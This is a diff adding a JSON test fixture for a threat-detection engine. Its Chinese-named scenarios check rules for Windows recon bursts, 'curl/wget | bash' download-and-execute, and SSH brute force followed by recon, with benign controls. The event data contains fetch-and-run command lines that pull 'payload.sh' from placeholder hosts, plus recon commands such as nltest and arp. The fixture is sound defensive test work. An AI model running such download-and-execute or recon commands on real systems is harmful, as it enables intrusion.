+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "nltest.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\nltest.exe"
+            },
+            "cmd_line": "nltest /dclist:"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "arp.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\arp.exe"
+            },
+            "cmd_line": "arp -a"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:windows-recon-burst",
+        "anchor": "6",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5",
+          "6"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "资产盘点每十分钟执行 ipconfig 与 systeminfo",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "ipconfig.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\ipconfig.exe"
+            },
+            "cmd_line": "ipconfig /all"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 5,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "systeminfo.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\systeminfo.exe"
+            },
+            "cmd_line": "systeminfo"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 600,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "ipconfig.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\ipconfig.exe"
+            },
+            "cmd_line": "ipconfig /all"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 605,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "systeminfo.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\systeminfo.exe"
+            },
+            "cmd_line": "systeminfo"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 1200,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "ipconfig.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\ipconfig.exe"
+            },
+            "cmd_line": "ipconfig /all"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 1205,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "systeminfo.exe",
+            "file": {
+              "path": "C:\\Windows\\System32\\systeminfo.exe"
+            },
+            "cmd_line": "systeminfo"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "脚本内 curl | bash：兄弟进程同一时刻启动",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s --connect-timeout 3 http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-pipe-shell",
+        "anchor": "1",
+        "evidence": [
+          "2",
+          "1"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "脚本内 curl | bash：读 stdin 的 shell 先被采到",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 11,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s --connect-timeout 3 http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-pipe-shell",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "wget -qO- | sh -s 带参数，三秒内共现",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "www-data",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "wget",
+            "file": {
+              "path": "/usr/bin/wget"
+            },
+            "cmd_line": "wget -qO- http://198.51.100.7/x",
+            "parent_process": {
+              "cmd_line": "sh -c id"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 13,
+        "group": "A",
+        "asset": "host-1",
+        "username": "www-data",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "dash",
+            "file": {
+              "path": "/usr/bin/dash"
+            },
+            "cmd_line": "sh -s - --quiet",
+            "parent_process": {
+              "cmd_line": "sh -c id"
+            }
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-pipe-shell",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "共现凑齐后再来探活 curl 不重复命中",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s --connect-timeout 3 http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 11,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 12,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s http://127.0.0.1:9100/metrics",
+            "parent_process": {
+              "cmd_line": "/usr/sbin/cron"
+            }
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-pipe-shell",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "监控探活 curl 与六秒后的交互式子 shell 不关联",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s http://127.0.0.1:9100/metrics",
+            "parent_process": {
+              "cmd_line": "/usr/sbin/cron"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 16,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "-bash"
+            }
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "先下载到文件再执行、sh -c 与登录 shell 都不是读 stdin",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -fsSL -o /tmp/install.sh https://example.invalid/install.sh",
+            "parent_process": {
+              "cmd_line": "-bash"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 11,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash /tmp/install.sh",
+            "parent_process": {
+              "cmd_line": "-bash"
+            }
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 12,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "dash",
+            "file": {
+              "path": "/usr/bin/dash"
+            },
+            "cmd_line": "sh -c 'echo hello'",
+            "parent_process": {
+              "cmd_line": "bash /tmp/install.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 12,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "-bash",
+            "parent_process": {
+              "cmd_line": "sshd: ops@pts/0"
+            }
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "下载与读 stdin 的 shell 不跨主机关联",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s --connect-timeout 3 http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-2",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "成功登录在失败集中之前，不构成爆破得手",
+    "events": [
+      {
+        "id": "6",
+        "seconds": 5,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 1,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "7",
+        "seconds": 90,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "whoami",
+            "file": {
+              "path": "/usr/bin/whoami"
+            },
+            "cmd_line": "whoami"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      },
+      {
+        "rule": "temporal:linux-bruteforce-then-recon",
+        "anchor": "7",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5",
+          "7"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "爆破得手的账号与执行侦察的账号不同",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-1",
+        "username": "deploy",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 1,
+          "user": {
+            "name": "deploy"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "7",
+        "seconds": 90,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "whoami",
+            "file": {
+              "path": "/usr/bin/whoami"
+            },
+            "cmd_line": "whoami"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "公网扫描爆破 root，运维用自己账号登录后排查",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "root"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "6",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 1,
+          "user": {
+            "name": "ops"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          },
+          "service": {
+            "name": "sshd"
+          }
+        }
+      },
+      {
+        "id": "7",
+        "seconds": 90,
+        "group": "A",
+        "asset": "host-1",
+        "username": "ops",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "whoami",
+            "file": {
+              "path": "/usr/bin/whoami"
+            },
+            "cmd_line": "whoami"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "wget -qO- | sh：输出到 stdout 照算",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "wget",
+            "file": {
+              "path": "/usr/bin/wget"
+            },
+            "cmd_line": "wget -qO- http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-pipe-shell",
+        "anchor": "1",
+        "evidence": [
+          "2",
+          "1"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "curl -f url | bash：-f 不是表单上传",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -f http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-pipe-shell",
+        "anchor": "1",
+        "evidence": [
+          "2",
+          "1"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "curl 输出到 /dev/null 与 bash -s 同时出现：不算管道下载（良性对照）",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl --silent --show-error --output /dev/null --connect-timeout 5 http://10.0.0.1:12345",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "curl POST 上传数据与 bash -s 同时出现：不算管道下载（良性对照）",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s -X POST -H Accept:application/json https://api.example.com/repos/x/pulls -d @/tmp/pr_body.json",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "curl 访问本机回环与 bash -s 同时出现：不算管道下载（良性对照）",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "curl",
+            "file": {
+              "path": "/usr/bin/curl"
+            },
+            "cmd_line": "curl -s -k localhost:9200/http_log-*/_search?size=0",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "wget 默认写文件与 bash -s 同时出现：不算管道下载（良性对照）",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "wget",
+            "file": {
+              "path": "/usr/bin/wget"
+            },
+            "cmd_line": "wget http://10.0.0.1/payload.sh",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "root",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "activity_id": 1,
+          "process": {
+            "name": "bash",
+            "file": {
+              "path": "/usr/bin/bash"
+            },
+            "cmd_line": "bash",
+            "parent_process": {
+              "cmd_line": "bash /tmp/linux.sh"
+            }
+          }
+        }
+      }
+    ],
+    "matches": []
+  }
+]
